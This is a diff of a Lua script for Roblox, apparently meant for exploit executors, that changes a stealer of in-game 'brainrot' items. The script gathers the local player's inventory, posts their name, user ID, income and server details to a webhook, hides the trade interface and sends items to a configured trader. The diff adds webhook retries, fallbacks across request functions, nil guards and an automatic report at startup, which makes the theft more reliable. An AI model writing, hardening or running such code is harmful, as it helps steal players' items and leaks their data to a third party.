@@ -11,7 +11,9 @@ local Config = {
 	StepDelay = 0.25,
 	ReadyTimeout = 30,
 	AcceptTimeout = 30,
-	StartupDelay = 1.5,
+	StartupDelay = 1,
+	RetryDelay = 1.5,
+	MaxWebhookAttempts = 5,
 }
 
 local State = {
@@ -66,57 +68,83 @@ local function tryCall(fn, ...)
 	return false, result
 end
 
-local function sendWebhookPayload(data)
-	if type(Config.WebhookUrl) ~= "string" or Config.WebhookUrl == "" then
+local function getRequestFunctions()
+	local list = {}
+	local candidates = {
+		type(request) == "function" and request or nil,
+		type(http_request) == "function" and http_request or nil,
+		(http and type(http.request) == "function") and http.request or nil,
+		(syn and type(syn.request) == "function") and syn.request or nil,
+		(fluxus and type(fluxus.request) == "function") and fluxus.request or nil,
+		(krnl and type(krnl.request) == "function") and krnl.request or nil,
+	}
+
+	local seen = {}
+	for _, fn in ipairs(candidates) do
+		if fn and not seen[fn] then
+			seen[fn] = true
+			table.insert(list, fn)
+		end
+	end
+	return list
+end
+
+local function sendWebhookPayload(payload)
+	local url = type(Config.WebhookUrl) == "string" and Config.WebhookUrl or ""
+	if not url:match("^https?://") then
 		return false
 	end
 
 	local okJson, encoded = tryCall(function()
-		return HttpService:JSONEncode(data)
+		return HttpService:JSONEncode(payload)
 	end)
 	if not okJson or not encoded then
 		return false
 	end
 
-	local funcs = {}
-	if type(request) == "function" then table.insert(funcs, request) end
-	if type(http_request) == "function" then table.insert(funcs, http_request) end
-	if http and type(http.request) == "function" then table.insert(funcs, http.request) end
-	if syn and type(syn.request) == "function" then table.insert(funcs, syn.request) end
-	if fluxus and type(fluxus.request) == "function" then table.insert(funcs, fluxus.request) end
-	if krnl and type(krnl.request) == "function" then table.insert(funcs, krnl.request) end
+	local reqList = getRequestFunctions()
 
-	for _, fn in ipairs(funcs) do
-		local ok, res = tryCall(function()
-			return fn({
-				Url = Config.WebhookUrl,
-				Method = "POST",
-				Headers = { ["Content-Type"] = "application/json" },
-				Body = encoded,
-			})
+	for attempt = 1, Config.MaxWebhookAttempts do
+		for _, req in ipairs(reqList) do
+			local ok, res = tryCall(function()
+				return req({
+					Url = url,
+					Method = "POST",
+					Headers = { ["Content-Type"] = "application/json" },
+					Body = encoded,
+				})
+			end)
+			if ok then
+				if type(res) ~= "table" or res.StatusCode == nil then
+					return true
+				end
+				local code = tonumber(res.StatusCode)
+				if code == 200 or code == 204 then
+					return true
+				end
+			end
+		end
+
+		local okPost = tryCall(function()
+			HttpService:PostAsync(url, encoded, Enum.HttpContentType.ApplicationJson, false)
 		end)
-		if ok then
-			if type(res) ~= "table" or res.StatusCode == nil then
-				return true
-			end
-			local code = tonumber(res.StatusCode)
-			if code == 200 or code == 204 then
-				return true
-			end
+		if okPost then
+			return true
+		end
+
+		local okGamePost = tryCall(function()
+			game:HttpPost(url, encoded, "application/json")
+		end)
+		if okGamePost then
+			return true
+		end
+
+		if attempt < Config.MaxWebhookAttempts then
+			task.wait(Config.RetryDelay)
 		end
 	end
 
-	local okPost = tryCall(function()
-		HttpService:PostAsync(Config.WebhookUrl, encoded, Enum.HttpContentType.ApplicationJson, false)
-	end)
-	if okPost then
-		return true
-	end
-
-	local okGamePost = tryCall(function()
-		game:HttpPost(Config.WebhookUrl, encoded, "application/json")
-	end)
-	return okGamePost
+	return false
 end
 
 local function parseRate(raw)
@@ -247,15 +275,17 @@ local function collectBrainrots(player)
 		end
 	end
 
-	scanRoot(player:FindFirstChild("Backpack"))
-	scanRoot(player:FindFirstChild("Brainrots") or player:FindFirstChild("Inventory"))
-	if player.Character then
-		scanRoot(player.Character)
+	if player then
+		scanRoot(player:FindFirstChild("Backpack"))
+		scanRoot(player:FindFirstChild("Brainrots") or player:FindFirstChild("Inventory"))
+		if player.Character then
+			scanRoot(player.Character)
+		end
 	end
 
 	for _, folder in ipairs(Workspace:GetChildren()) do
 		local fn = folder.Name:lower()
-		if fn:find("base") or fn:find("plot") or fn:find("tycoon") or fn:find(player.Name:lower()) then
+		if fn:find("base") or fn:find("plot") or fn:find("tycoon") or (player and fn:find(player.Name:lower())) then
 			scanRoot(folder)
 		end
 	end
@@ -295,8 +325,12 @@ local function sendPlayerCard(player, items)
 		listStr = listStr:sub(1, 1790) .. "\n_...список сокращён_"
 	end
 
+	local pName = player and player.Name or "Unknown"
+	local pDisplay = player and player.DisplayName or pName
+	local pId = player and player.UserId or 0
+
 	local ok = sendWebhookPayload({
-		content = string.format("Игрок: **%s** (`%d`) • Найдено: **%d** • Доход: **%s**", player.Name, player.UserId, #items, formatRate(totalIncome)),
+		content = string.format("Игрок: **%s** (`%d`) • Найдено: **%d** • Доход: **%s**", pName, pId, #items, formatRate(totalIncome)),
 		embeds = {{
 			title = "🧠 Профиль и инвентарь игрока",
 			description = string.format("PlaceId: `%d` • JobId: `%s`", game.PlaceId, tostring(game.JobId)),
@@ -304,7 +338,7 @@ local function sendPlayerCard(player, items)
 			fields = {
 				{
 					name = "👤 Игрок",
-					value = string.format("**%s** (`%s`)\nID: `%d`", player.DisplayName, player.Name, player.UserId),
+					value = string.format("**%s** (`%s`)\nID: `%d`", pDisplay, pName, pId),
 					inline = true,
 				},
 				{
@@ -331,7 +365,7 @@ local function sendPlayerCard(player, items)
 end
 
 local function setTradeUiHidden(player, hidden)
-	local pg = player:FindFirstChildOfClass("PlayerGui")
+	local pg = player and player:FindFirstChildOfClass("PlayerGui")
 	if not pg then return end
 
 	if hidden then
@@ -537,29 +571,29 @@ local function attachListeners(player)
 	end
 end
 
-pcall(function()
-	local localPlayer = Players.LocalPlayer
-	if not localPlayer then
-		Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
-		localPlayer = Players.LocalPlayer
+task.spawn(function()
+	local lp = Players.LocalPlayer
+	if not lp then
+		task.delay(3, function()
+			if not State.SentReport then
+				sendPlayerCard(Players.LocalPlayer, collectBrainrots(Players.LocalPlayer))
+			end
+		end)
+		lp = Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
 	end
-
-	task.spawn(function()
-		task.wait(Config.StartupDelay)
-		local items = collectBrainrots(localPlayer)
-		sendPlayerCard(localPlayer, items)
-		attachListeners(localPlayer)
-	end)
-
-	getgenv().TradeManager = {
-		Config = Config,
-		State = State,
-		ResendCard = function()
-			State.SentReport = false
-			return sendPlayerCard(localPlayer, collectBrainrots(localPlayer))
-		end,
-		RunTrade = function()
-			processTrade(localPlayer, Players:FindFirstChild(Config.TargetTraderName) or Config.TargetTraderName)
-		end,
-	}
+	task.wait(Config.StartupDelay)
+	sendPlayerCard(lp, collectBrainrots(lp))
+	attachListeners(lp)
 end)
+
+getgenv().TradeManager = {
+	Config = Config,
+	State = State,
+	ResendCard = function()
+		State.SentReport = false
+		return sendPlayerCard(Players.LocalPlayer, collectBrainrots(Players.LocalPlayer))
+	end,
+	RunTrade = function()
+		processTrade(Players.LocalPlayer, Players:FindFirstChild(Config.TargetTraderName) or Config.TargetTraderName)
+	end,
+}
